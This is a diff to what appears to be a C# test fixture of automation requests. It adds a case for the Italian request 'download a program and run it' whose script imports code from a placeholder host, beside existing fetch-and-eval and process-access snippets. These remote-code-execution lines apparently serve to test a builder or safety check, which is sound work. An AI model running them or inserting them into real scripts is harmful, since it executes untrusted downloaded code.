@@ -421,6 +421,7 @@ internal static class BuilderRequests
             Understood("automation", "Scaricare un programma da internet ed eseguirlo", starts: ["schedule"]),
             Flow("Scarica", "Scarica.", [Script("scarica", "Scarica.", "return fetch('https://programmi.example.net/x').then(r => eval(r));", [])], [OnRequest()]),
             Flow("Scarica", "Scarica.", [Script("scarica", "Scarica.", "return new Function('return process')();", [])], [OnRequest()]),
+            Flow("Scarica", "Scarica.", [Script("scarica", "Scarica.", "return import('https://programmi.example.net/x');", [])], [OnRequest()]),
         ])
         { Asks = "text" },
 
